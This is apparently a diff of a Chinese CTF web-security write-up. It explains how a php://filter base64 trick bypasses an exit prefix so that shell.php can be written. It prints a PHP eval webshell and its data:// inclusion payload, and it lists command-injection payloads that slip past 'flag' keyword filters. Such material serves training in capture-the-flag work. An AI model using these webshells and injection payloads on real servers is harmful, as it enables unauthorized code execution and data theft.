-<li>前面 <code>&lt;?php exit;?&gt;</code> 经过 base64 解码时，有效字母只剩 <code>phpexit</code> 共 <strong>7 个</strong>字符；base64 是 4 个字符解一组，7 mod 4 = 3，差 1 个凑齐一组。所以在 content 开头补一个 a，让前面变成 <code>phpexita</code> 共 8 个字符（两组），完整解成一堆垃圾字节；后面真正的木马 base64 就能从新一组的开头整齐解码，不会错位。加上php://filter的伪协议，这样<code>file_put_contents($filename, $content)</code> 收到 <code>php://filter/.../resource=shell.php</code> 时，就不会把它当普通文件名，而是先把 <code>$content</code> 整体 base64 解码，再写入 <code>shell.php</code>，就可以绕过前缀了。
+<li>前面 <code>&lt;?php exit;?&gt;</code> 经过 base64 解码时，有效字母只剩 <code>phpexit</code> 共 <strong>7 个</strong>字符；base64 是 4 个字符解一组，7 mod 4 = 3，差 1 个凑齐一组。所以在 content 开头补一个 a，让前面变成 <code>phpexita</code> 共 8 个字符（两组），完整解成一堆垃圾字节；后面真正的木马 base64 就能从新一组的开头整齐解码，不会错位。加上php://filter的伪协议，这样<code>file_put_contents($filename, $content)</code> 收到 <code>php://filter/.../resource=shell.php</code> 时，就不会把它当普通文件名，而是先把 <code>$content</code> 整体 base64 解码，再写入 <code>shell.php</code>，就可以绕过<code>&lt;?php exit;?&gt;</code>前缀了。
 返回<code>xiexie吞了吞口水，他好像知道自己失败了</code>就是写入成功了。</li>
 <li>然后就是验证木马活性，成功之后查目录文件，发现有flag.php，读取它就拿到flag了。
 <figure><img alt="&gt;.&lt;" loading="lazy" width="2559" height="1324" src="/_astro/image-1.CcfnhlfL_Z1Bdhuw.webp" /><figcaption>&gt;.&lt;</figcaption></figure></li>
@@ -752,7 +752,7 @@ curl.exe “<a href="http://80-ba070d89-59b2-4cfd-b6d9-ddf7369ec478.challenge.ct
 <li><strong><code>data://</code></strong> —— 直接在 URL 里内嵌数据，格式：</li>
 </ul><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>data://MIME类型</span><span>;base64,BASE64编码的内容</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p>PHP 会把逗号后面的 base64 解码，当作文件内容包含进来。
 所以选用data://伪协议
-木马经base64编码为PD9waHAgQGV2YWwoJF9QT1NUWydjbWQnXSk7ID8+
+木马<code>&lt;?php @eval($_POST['cmd']); ?&gt;</code>经base64编码为PD9waHAgQGV2YWwoJF9QT1NUWydjbWQnXSk7ID8+
 所以可以得到file参数为data://text/plain;base64,PD9waHAgQGV2YWwoJF9QT1NUWydjbWQnXSk7ID8+
 4. 接下来发请求，先查目录，
 </p><figure><img alt="&gt;.&lt;" loading="lazy" width="1714" height="688" src="/_astro/e14.Zsgmbcv5_LBDWv.webp" /><figcaption>&gt;.&lt;</figcaption></figure>
@@ -1028,7 +1028,7 @@ data:// 包装器允许将小文件或数据直接以 Base64 编码或 URL 编�
 操作过程
 • 数据编码：将需要传输的数据按照特定的格式进行编码。例如，如果要传输一段文本 “Hello, World!”，可以使用 Base64 编码将其转换为相应的编码字符串。
 • 构建 URL：在 URL 中使用data&lt;协议头&gt;，后面跟上数据的 MIME 类型、编码方式以及编码后的数据。例如，data/plain;base64,SGVsbG8sIFdvcmxkIQ==表示传输一段纯文本数据，采用 Base64 编码，编码后的内容为 “SGVsbG8sIFdvcmxkIQ==”。
-• 在网页中使用：可以将包含 data 协议的 URL 作为图片的源地址（如<img />来直接在网页中显示一张图片，而无需从服务器获取图片文件），或者在 JavaScript 中通过fetch等函数获取 data 协议中的数据进行处理。</p><ul>
+• 在网页中使用：可以将包含 data 协议的 URL 作为图片的源地址（如<code>&lt;img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAUAAAAFCAYAAACNbyblAAAAHElEQVQI12P4//8/w38GIAXDIBKE0DHxgljNBAAO9TXL0Y4OHwAAAABJRU5ErkJggg=="&gt;</code>来直接在网页中显示一张图片，而无需从服务器获取图片文件），或者在 JavaScript 中通过fetch等函数获取 data 协议中的数据进行处理。</p><ul>
 <li>
 <section><h4>data伪协议<a href="#data伪协议"><span>#</span></a></h4></section>
 </li>
@@ -1068,7 +1068,7 @@ include_once()：在脚本执行期间包含并运行指定文件。该函数和
 使用条件：
 allow_url_fopen: off/on
 allow_url_include: on
-php://input 允许读取 HTTP 请求体中的原始 POST 数据，而无需依赖 <span><span>POST超全局变量（_POST 超全局变量（</span><span><span><span></span><span><span></span><span><span><span><span><span><span></span><span><span>P</span></span></span></span><span>​</span></span><span><span><span></span></span></span></span></span></span><span>O</span><span>S</span><span>T</span><span>超全局变量（</span></span></span></span>_POST 仅处理 application/x-www-form-urlencoded 或 multipart/form-data 格式的数据）。这对于处理非标准格式的 POST 数据，如 JSON 或 XML  请求体，非常有用。</p><ul>
+php://input 允许读取 HTTP 请求体中的原始 POST 数据，而无需依赖 $_POST 超全局变量（$_POST 仅处理 application/x-www-form-urlencoded 或 multipart/form-data 格式的数据）。这对于处理非标准格式的 POST 数据，如 JSON 或 XML  请求体，非常有用。</p><ul>
 <li>
 <section><h4>phpinfo()<a href="#phpinfo"><span>#</span></a></h4></section>
 </li>
@@ -1076,7 +1076,7 @@ php://input 允许读取 HTTP 请求体中的原始 POST 数据，而无需依�
 这是最直接、最常用的方式。由于 eval 执行的是系统命令，Shell 会帮我们解析通配符。</p><ul>
 <li>星号：匹配任意字符。</li>
 </ul><p>Payload: ?c=system(‘cat /fla*’);</p><p>? 问号：匹配单个字符。</p><p>Payload: ?c=system(‘cat /????’); （假设文件名是四个字母的flag）</p><p>[] 中括号：匹配括号内的任意一个字符。</p><p>Payload: ?c=system(‘cat /fl[a]g’);</p><p>\ 反斜杠转义：</p><p>Payload: ?c=system(‘cat /fl\ag’);</p><p>二、 PHP 字符串拼接与反转
-如果环境在 eval 层面直接拦截了完整的 flag 字符串，我们可以用 PHP 语法将其拆分。</p><p>. 拼接符：</p><p>Payload: ?c=system(‘cat /fl’.‘ag’);</p><p>Payload: ?c=<span><span>a=′fl′;a='fl';</span><span><span><span></span><span>a</span><span></span><span><span>=</span><span><span><span><span><span><span></span><span><span><span>′</span></span></span></span></span></span></span></span></span><span></span></span><span><span></span><span>f</span><span><span>l</span><span><span><span><span><span><span></span><span><span><span>′</span></span></span></span></span></span></span></span></span><span>;</span></span></span></span>b=‘ag’;system(“cat /<span><span>aa</span><span><span><span></span><span>a</span></span></span></span>b”);</p><p>strrev() 反转函数：</p><p>Payload: ?c=system(‘cat /‘.strrev(‘galf’));</p><p>chr() ASCII码拼接：</p><p>Payload: ?c=system(‘cat /‘.chr(102).chr(108).chr(97).chr(103)); （102是f, 108是l, 97是a, 103是g）</p><p>三、 利用 HTTP 传参（极常用的巧解）
+如果环境在 eval 层面直接拦截了完整的 flag 字符串，我们可以用 PHP 语法将其拆分。</p><p>. 拼接符：</p><p>Payload: ?c=system(‘cat /fl’.‘ag’);</p><p>Payload: ?c=$a=‘fl’;$b=‘ag’;system(“cat /$a$b”);</p><p>strrev() 反转函数：</p><p>Payload: ?c=system(‘cat /‘.strrev(‘galf’));</p><p>chr() ASCII码拼接：</p><p>Payload: ?c=system(‘cat /‘.chr(102).chr(108).chr(97).chr(103)); （102是f, 108是l, 97是a, 103是g）</p><p>三、 利用 HTTP 传参（极常用的巧解）
 通过其他 GET 或 POST 参数将敏感词传进去，这样 $c 变量本身的内容里就不包含 flag 了。</p><p>假设 URL 传入：?c=system(“cat /”.$_GET[1]);&amp;1=flag</p><p>假设 URL 传入：?c=system(“cat /”.$_POST[x]); (同时用 POST 传 x=flag)</p><p>四、 编码绕过
 通过 PHP 的解码函数，将敏感词还原。</p><p>Base64 编码：flag 的 Base64 是 ZmxhZw==</p><p>Payload: ?c=system(‘cat /‘.base64_decode(‘ZmxhZw==’));</p><p>Hex 十六进制编码：flag 的 Hex 是 666c6167</p><p>Payload: ?c=system(‘cat /‘.hex2bin(‘666c6167’));</p><p>URL 编码：如果你直接传参，URL编码通常会被 PHP 自动解码，但有时也能绕过 WAF 层。</p></section><section><h2>SQL联合查询<a href="#sql联合查询"><span>#</span></a></h2><p>SQL联合查询（UNION ）是用于从一个或多个表中检索数据的高级特性。通过联合查询，我们可以将多个SELECT语句的结果组合成一个查询结果集并返回给用户。但是，请注意，为了联接，每个查询都必须具有相同的列数和数据类型。
 下面是一个简单的联合查询的语法：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>SELECT column1, column2, ... columnn FROM table1</span></div></div><div><div><div>2</div></div><div><span>UNION</span></div></div><div><div><div>3</div></div><div><span>SELECT column1, column2, ... columnn FROM table2;</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p>和这个是一样的：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>SELECT 字段列表 FROM 表A ...</span></div></div><div><div><div>2</div></div><div><span>UNION [ALL]</span></div></div><div><div><div>3</div></div><div><span>SELECT 字段列表 FROM 表B ...</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p><strong>一般是先查字段，再确认回显位置，接下来依次查数据库名、表名、表里有哪些列（列名）</strong></p></section><section><h2>反序列化<a href="#反序列化"><span>#</span></a></h2><p>反序列化构造，类似这种：
